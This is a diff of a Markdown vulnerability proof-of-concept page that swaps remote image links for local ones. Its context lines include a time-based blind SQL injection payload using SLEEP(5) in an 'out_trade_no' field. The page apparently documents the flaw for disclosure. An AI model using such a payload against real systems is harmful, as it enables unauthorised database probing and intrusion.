@@ -8,7 +8,7 @@
 "template/t1/assets/js/odometer.min.js"
 ```
 
-![image-20240716201017098](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407162010214.png)
+![image-20240716201017098](images/1gonC202407162010214.png)
 
 ## poc
 
@@ -38,7 +38,7 @@ Priority: u=0, i
 out_trade_no=' AND (SELECT 4286 FROM (SELECT(SLEEP(5)))ztQX)-- rLAn
 ```
 
-![image-20240716201023750](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407162010821.png)
+![image-20240716201023750](images/kQrHw202407162010821.png)
 
 
 
